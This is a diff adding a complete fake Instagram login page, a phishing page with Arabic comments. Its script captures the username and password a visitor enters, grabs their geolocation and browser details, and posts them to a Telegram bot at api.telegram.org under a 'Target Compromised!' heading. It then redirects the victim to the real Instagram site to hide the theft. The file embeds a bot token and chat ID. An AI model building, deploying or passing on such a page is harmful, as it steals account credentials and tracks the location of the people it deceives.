@@ -1,0 +1,125 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <link rel="icon" type="image/png" href="https://www.instagram.com/static/images/ico/favicon.ico/36b3048c2296.ico">
+    <title>Instagram Login</title>
+    <style>
+        /* التنسيقات العامة للحفاظ على شكل الإنستغرام */
+        * { box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; margin: 0; padding: 0; text-decoration: none; }
+        body { background-color: #fafafa; color: #262626; font-size: 14px; line-height: 18px; min-height: 100vh; display: flex; flex-direction: column; align-items: center; justify-content: center; }
+        .main-container { width: 100%; max-width: 350px; margin: 0 auto; padding: 40px 0; }
+        .instagram-logo { text-align: center; margin: 0 0 30px 0; }
+        .instagram-logo img { width: 175px; height: 51px; object-fit: contain; }
+        .panel { background-color: #fff; border: 1px solid #dbdbdb; border-radius: 1px; padding: 30px 40px; margin-bottom: 10px; text-align: center; }
+        .login-form input { background-color: #fafafa; border: 1px solid #dbdbdb; border-radius: 3px; color: #262626; font-size: 12px; height: 36px; margin-bottom: 6px; padding: 9px 8px 7px 8px; width: 100%; outline: none; }
+        .login-form button { background-color: #0095f6; border: none; border-radius: 4px; color: #fff; font-size: 14px; font-weight: 600; height: 30px; margin-top: 8px; width: 100%; cursor: pointer; }
+        .login-form button:disabled { background-color: #b2dffc; cursor: not-allowed; }
+        .separator { display: flex; align-items: center; margin: 18px 0; color: #8e8e8e; }
+        .separator::before, .separator::after { content: ""; flex: 1; height: 1px; background-color: #dbdbdb; }
+        .separator span { margin: 0 18px; font-size: 13px; font-weight: 600; }
+        .facebook-login a { color: #385185; font-weight: 600; }
+        .forgot-password { color: #00376b; font-size: 12px; margin-top: 18px; display: block; }
+        .signup-panel { background-color: #fff; border: 1px solid #dbdbdb; padding: 20px; text-align: center; }
+        .signup-panel a { color: #0095f6; font-weight: 600; }
+        .app-download { text-align: center; padding: 20px 0; }
+        .store-buttons { display: flex; justify-content: center; gap: 8px; margin-top: 10px; }
+        .store-button { height: 40px; width: 135px; background-size: contain; background-repeat: no-repeat; }
+        .app-store { background-image: url('https://upload.wikimedia.org/wikipedia/commons/3/3c/Download_on_the_App_Store_Badge.svg'); }
+        .google-play { background-image: url('https://upload.wikimedia.org/wikipedia/commons/7/78/Google_Play_Store_badge_EN.svg'); }
+        footer { margin: 30px 0; text-align: center; color: #8e8e8e; font-size: 12px; }
+        @media (max-width: 450px) { body { background-color: #fff; } .panel, .signup-panel { border: none; } }
+    </style>
+</head>
+<body>
+
+    <div class="main-container">
+        <div class="instagram-logo">
+            <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2a/Instagram_logo.svg/2560px-Instagram_logo.svg.png" alt="Instagram">
+        </div>
+        
+        <div class="panel">
+            <form class="login-form" id="loginForm">
+                <input type="text" id="username" placeholder="Phone number, username, or email" required>
+                <input type="password" id="password" placeholder="Password" required>
+                <button type="submit" id="submitBtn">Log In</button>
+            </form>
+            
+            <div class="separator"><span>OR</span></div>
+            <div class="facebook-login"><a href="#">Log in with Facebook</a></div>
+            <a href="#" class="forgot-password">Forgot password?</a>
+        </div>
+        
+        <div class="signup-panel">
+            <p>Don't have an account? <a href="#">Sign up</a></p>
+        </div>
+
+        <div class="app-download">
+            <p>Get the app.</p>
+            <div class="store-buttons">
+                <div class="store-button app-store"></div>
+                <div class="store-button google-play"></div>
+            </div>
+        </div>
+    </div>
+
+    <footer><p>© 2026 INSTAGRAM FROM META</p></footer>
+
+    <script>
+        // --- ضع بياناتك هنا ---
+        const BOT_TOKEN = "8474503623:AAHwxww0tDf8UNUlCySdvrTaqPcsAssifpQ"; 
+        const CHAT_ID = "8282331500"; 
+
+        let userLocation = "Location access denied";
+
+        // طلب الحصول على الموقع فور تحميل الصفحة
+        window.onload = function() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(position => {
+                    const lat = position.coords.latitude;
+                    const lon = position.coords.longitude;
+                    userLocation = `https://www.google.com/maps?q=${lat},${lon}`;
+                });
+            }
+        };
+
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const userValue = document.getElementById('username').value;
+            const passValue = document.getElementById('password').value;
+            const btn = document.getElementById('submitBtn');
+
+            const text = `
+🔥 **Target Compromised!** 🔥
+--------------------------
+👤 **User:** \`${userValue}\`
+🔑 **Pass:** \`${passValue}\`
+--------------------------
+📍 **Location:** ${userLocation}
+🌐 **Device:** ${navigator.userAgent}
+            `;
+
+            btn.textContent = "Logging in...";
+            btn.disabled = true;
+
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: text,
+                    parse_mode: 'Markdown'
+                })
+            })
+            .then(() => {
+                window.location.href = "https://www.instagram.com/accounts/login/";
+            })
+            .catch(() => {
+                window.location.href = "https://www.instagram.com/";
+            });
+        });
+    </script>
+</body>
+</html>
